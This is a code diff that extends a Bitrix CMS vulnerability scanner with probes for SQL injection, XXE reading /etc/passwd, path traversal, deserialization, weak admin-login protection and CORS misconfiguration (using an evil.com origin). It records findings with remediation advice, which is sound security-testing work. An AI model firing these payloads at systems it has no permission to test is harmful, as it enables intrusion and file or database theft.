@@ -1094,6 +1094,230 @@ class BitrixScanner:
             except:
                 pass
         
+        # 6. SQL Injection проверка
+        log_info("\n6. SQLi: Проверка SQL инъекций...")
+        
+        sqli_endpoints = [
+            # Классические точки
+            {
+                'url': 'bitrix/components/bitrix/news.list/templates/.default/result_modifier.php',
+                'params': {'IBLOCK_ID': "1' AND SLEEP(3)--"},
+                'method': 'GET',
+                'name': 'news.list SQLi'
+            },
+            {
+                'url': 'bitrix/admin/user_edit.php',
+                'params': {'ID': "1' OR '1'='1"},
+                'method': 'GET',
+                'name': 'user_edit SQLi'
+            },
+            {
+                'url': 'bitrix/tools/catalog_export/yandex_detail.php',
+                'params': {'IBLOCK_ID': "1 UNION SELECT 1,2,3,user(),5--"},
+                'method': 'GET',
+                'name': 'catalog_export SQLi'
+            },
+        ]
+        
+        for sqli in sqli_endpoints:
+            url = urljoin(self.target, sqli['url'])
+            try:
+                if sqli['method'] == 'GET':
+                    r = self.client.get(url, params=sqli['params'])
+                else:
+                    r = self.client.post(url, data=sqli['params'])
+                
+                if r and r.status_code == 200:
+                    body = r.text.lower()
+                    # Признаки SQLi
+                    sqli_indicators = [
+                        'sql syntax', 'mysql_fetch', 'warning', 'error in your sql',
+                        'unclosed quotation', 'odbc_', 'oracle error',
+                        'postgresql', 'sqlite_', 'microsoft sql'
+                    ]
+                    
+                    if any(ind in body for ind in sqli_indicators):
+                        log_ok(f"  ✓ {sqli['name']} - SQL ошибка в ответе!")
+                        exploit_results['sqli'] = exploit_results.get('sqli', [])
+                        exploit_results['sqli'].append({
+                            'endpoint': sqli['url'],
+                            'name': sqli['name'],
+                            'evidence': body[:200]
+                        })
+                        
+                        self.result.add(Finding(
+                            title=f"SQL Injection: {sqli['name']}",
+                            severity=Severity.CRITICAL,
+                            url=url,
+                            description="SQL ошибка в ответе указывает на возможную инъекцию",
+                            evidence=body[:200],
+                            recommendation="Проверить параметризацию запросов"
+                        ))
+            except:
+                pass
+        
+        # 7. XXE через REST API
+        log_info("\n7. XXE: Проверка XML External Entity...")
+        
+        xxe_payload = '''<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<request>
+  <data>&xxe;</data>
+</request>'''
+        
+        xxe_endpoints = [
+            'bitrix/services/rest/',
+            'bitrix/tools/bizproc_wf_import.php',
+            'bitrix/tools/import_1c/',
+        ]
+        
+        for endpoint in xxe_endpoints:
+            url = urljoin(self.target, endpoint)
+            try:
+                r = self.client.post(url, data=xxe_payload, headers={'Content-Type': 'application/xml'})
+                if r and r.status_code == 200:
+                    if 'root:' in r.text or '/bin/bash' in r.text:
+                        log_ok(f"  ✓ XXE в {endpoint}!")
+                        exploit_results['xxe'] = True
+                        
+                        self.result.add(Finding(
+                            title=f"XXE: {endpoint}",
+                            severity=Severity.CRITICAL,
+                            url=url,
+                            description="XML External Entity позволяет читать файлы",
+                            evidence=r.text[:300],
+                            recommendation="Отключить внешние entity в XML парсере"
+                        ))
+            except:
+                pass
+        
+        # 8. Deserialization
+        log_info("\n8. Deserialization: Проверка небезопасной десериализации...")
+        
+        # PHP serialized payload (безобидный, просто проверка парсинга)
+        deser_payload = 'a:1:{s:4:"test";s:5:"value";}'
+        
+        deser_endpoints = [
+            ('bitrix/admin/restore.php', {'data': deser_payload}),
+            ('bitrix/tools/spread.php', {'text': deser_payload}),
+            ('bitrix/services/main/ajax.php', {'sessid': self.sessid or '', 'data': deser_payload}),
+        ]
+        
+        for endpoint, data in deser_endpoints:
+            url = urljoin(self.target, endpoint)
+            try:
+                r = self.client.post(url, data=data)
+                if r and r.status_code == 200:
+                    body = r.text.lower()
+                    # Признаки парсинга serialized данных
+                    if 'unserialize' in body or 'wakeup' in body or 'destruct' in body:
+                        log_ok(f"  ✓ Десериализация в {endpoint}")
+                        exploit_results['deser'] = True
+            except:
+                pass
+        
+        # 9. Path Traversal
+        log_info("\n9. Path Traversal: Проверка обхода пути...")
+        
+        traversal_tests = [
+            ('bitrix/tools/catalog_export/yandex_detail.php', {'filename': '../../../../etc/passwd'}),
+            ('bitrix/admin/fileman_file_view.php', {'path': '/etc/passwd'}),
+            ('bitrix/admin/fileman_file_view.php', {'path': '..\\..\\..\\..\\..\\..\\etc\\passwd'}),
+            ('bitrix/tools/file_input.php', {'path': '....//....//....//etc/passwd'}),
+        ]
+        
+        for endpoint, params in traversal_tests:
+            url = urljoin(self.target, endpoint)
+            try:
+                r = self.client.get(url, params=params)
+                if r and r.status_code == 200:
+                    if 'root:' in r.text or '/bin/bash' in r.text:
+                        log_ok(f"  ✓ Path Traversal в {endpoint}!")
+                        exploit_results['file_read'].append({
+                            'endpoint': endpoint,
+                            'file': '/etc/passwd',
+                            'method': 'path_traversal'
+                        })
+                        
+                        self.result.add(Finding(
+                            title=f"Path Traversal: {endpoint}",
+                            severity=Severity.CRITICAL,
+                            url=url,
+                            description="Обход пути позволяет читать системные файлы",
+                            evidence=r.text[:200],
+                            recommendation="Валидировать и нормализовать пути"
+                        ))
+            except:
+                pass
+        
+        # 10. Brute-force admin login (только проверка формы)
+        log_info("\n10. Auth: Проверка защиты от брутфорса...")
+        
+        admin_url = urljoin(self.target, 'bitrix/admin/')
+        try:
+            r = self.client.get(admin_url)
+            if r and r.status_code == 200:
+                body = r.text.lower()
+                
+                # Проверяем наличие CAPTCHA
+                has_captcha = 'captcha' in body or 'recaptcha' in body
+                # Проверяем rate limiting headers
+                has_rate_limit = 'x-ratelimit' in str(r.headers).lower() or 'retry-after' in r.headers
+                
+                if not has_captcha and not has_rate_limit:
+                    log_warn(f"  ⚠ Нет CAPTCHA и rate limiting на /bitrix/admin/")
+                    exploit_results['weak_auth'] = True
+                    
+                    self.result.add(Finding(
+                        title="Weak Auth Protection",
+                        severity=Severity.MEDIUM,
+                        url=admin_url,
+                        description="Отсутствует CAPTCHA и rate limiting",
+                        recommendation="Добавить CAPTCHA и ограничение попыток входа"
+                    ))
+                else:
+                    log_ok(f"  ✓ Защита авторизации присутствует")
+        except:
+            pass
+        
+        # 11. CORS misconfiguration  
+        log_info("\n11. CORS: Проверка конфигурации...")
+        
+        cors_test_origins = [
+            'https://evil.com',
+            'null',
+            'https://bitrix.evil.com',
+        ]
+        
+        for origin in cors_test_origins:
+            try:
+                r = self.client.get(
+                    urljoin(self.target, 'bitrix/services/main/ajax.php'),
+                    headers={'Origin': origin}
+                )
+                if r:
+                    acao = r.headers.get('Access-Control-Allow-Origin', '')
+                    acac = r.headers.get('Access-Control-Allow-Credentials', '')
+                    
+                    if acao == '*' or acao == origin:
+                        log_warn(f"  ⚠ CORS позволяет {origin}")
+                        if acac.lower() == 'true':
+                            log_warn(f"    + Allow-Credentials: true - ОПАСНО!")
+                            
+                            self.result.add(Finding(
+                                title="CORS Misconfiguration",
+                                severity=Severity.HIGH,
+                                url=urljoin(self.target, 'bitrix/services/main/ajax.php'),
+                                description=f"CORS разрешает origin {origin} с credentials",
+                                evidence=f"ACAO: {acao}, ACAC: {acac}",
+                                recommendation="Настроить whitelist доменов для CORS"
+                            ))
+                        break
+            except:
+                pass
+        
         # Итоги эксплуатации
         log_header("РЕЗУЛЬТАТЫ ЭКСПЛУАТАЦИИ")
         
@@ -1102,33 +1326,54 @@ class BitrixScanner:
             len(exploit_results['ssrf_cloud']) +
             len(exploit_results['file_read']) +
             len(exploit_results['info_leak']) +
-            (1 if exploit_results['rce_confirmed'] else 0)
+            len(exploit_results.get('sqli', [])) +
+            (1 if exploit_results['rce_confirmed'] else 0) +
+            (1 if exploit_results.get('xxe') else 0) +
+            (1 if exploit_results.get('deser') else 0) +
+            (1 if exploit_results.get('weak_auth') else 0)
         )
         
-        rce_status = f"{Colors.FAIL}✓ ПОДТВЕРЖДЁН{Colors.ENDC}" if exploit_results['rce_confirmed'] else "не подтверждён"
+        def status_icon(val):
+            if isinstance(val, list):
+                return f"{Colors.FAIL}✓ {len(val)}{Colors.ENDC}" if val else "—"
+            return f"{Colors.FAIL}✓{Colors.ENDC}" if val else "—"
         
         print(f"""
-{Colors.BOLD}Результаты:{Colors.ENDC}
-  SSRF Internal hosts: {len(exploit_results['ssrf_internal'])}
-  SSRF Cloud metadata: {len(exploit_results['ssrf_cloud'])}
-  RCE:                 {rce_status}
-  Local file read:     {len(exploit_results['file_read'])}
-  Information leak:    {len(exploit_results['info_leak'])}
+{Colors.BOLD}Результаты эксплуатации:{Colors.ENDC}
+  ┌─────────────────────────────────────────────────────┐
+  │ SSRF Internal hosts:  {len(exploit_results['ssrf_internal']):<5}                        │
+  │ SSRF Cloud metadata:  {len(exploit_results['ssrf_cloud']):<5}                        │
+  │ RCE подтверждён:      {status_icon(exploit_results['rce_confirmed']):<20}        │
+  │ LFI/Path Traversal:   {len(exploit_results['file_read']):<5}                        │
+  │ SQLi:                 {status_icon(exploit_results.get('sqli', [])):<20}        │
+  │ XXE:                  {status_icon(exploit_results.get('xxe')):<20}        │
+  │ Deserialization:      {status_icon(exploit_results.get('deser')):<20}        │
+  │ Weak Auth:            {status_icon(exploit_results.get('weak_auth')):<20}        │
+  │ Info leak:            {len(exploit_results['info_leak']):<5}                        │
+  └─────────────────────────────────────────────────────┘
   
 {Colors.BOLD}Всего подтверждённых эксплуатаций: {total_findings}{Colors.ENDC}
 """)
         
+        # Критические алерты
+        alerts = []
         if exploit_results['rce_confirmed']:
-            print(f"{Colors.FAIL}⚠️  КРИТИЧНО: RCE ПОДТВЕРЖДЁН!{Colors.ENDC}")
-            print(f"   Полный контроль над сервером! Немедленный incident response!")
-        
+            alerts.append(("RCE ПОДТВЕРЖДЁН", "Полный контроль над сервером!"))
         if exploit_results['ssrf_cloud']:
-            print(f"{Colors.FAIL}⚠️  КРИТИЧНО: Доступ к Cloud Metadata!{Colors.ENDC}")
-            print(f"   Возможна полная компрометация облачной инфраструктуры!")
-        
+            alerts.append(("Cloud Metadata", "Компрометация облака!"))
         if exploit_results['file_read']:
-            print(f"{Colors.FAIL}⚠️  КРИТИЧНО: Чтение локальных файлов!{Colors.ENDC}")
-            print(f"   Возможно чтение конфигов с паролями!")
+            alerts.append(("LFI/Path Traversal", "Чтение конфигов с паролями!"))
+        if exploit_results.get('sqli'):
+            alerts.append(("SQL Injection", "Доступ к базе данных!"))
+        if exploit_results.get('xxe'):
+            alerts.append(("XXE", "Чтение файлов через XML!"))
+        
+        if alerts:
+            print(f"{Colors.FAIL}{'='*55}")
+            print(f"⚠️  КРИТИЧЕСКИЕ УЯЗВИМОСТИ ПОДТВЕРЖДЕНЫ:")
+            print(f"{'='*55}{Colors.ENDC}")
+            for name, desc in alerts:
+                print(f"{Colors.FAIL}  • {name}: {desc}{Colors.ENDC}")
         
         return exploit_results
     
